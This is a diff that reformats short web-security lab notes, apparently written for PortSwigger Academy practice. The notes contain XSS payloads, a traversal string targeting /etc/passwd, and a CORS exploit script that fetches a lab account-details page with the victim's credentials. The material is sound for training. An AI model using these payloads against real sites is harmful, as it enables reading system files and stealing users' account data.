@@ -1,12 +1,13 @@
-##xss
-'-alert(1)-'
-<img src=1 onerror=alert(1)>
+## XSS
+`'-alert(1)-'`
+`<img src=1 onerror=alert(1)>`
 
-##file traversal-
-../../../etc/passwd
+## File Traversal
+`../../../etc/passwd`
 
-##cors:
-exploit server- 
+## CORS
+# Exploit Server
+```js
 <script>
         const request = new XMLHttpRequest();
         request.open('GET', 'https://LAB-ID.web-security-academy.net/accountDetails', true);
@@ -18,3 +19,4 @@ exploit server-
         request.withCredentials = true;
         request.send();
 </script>
+```
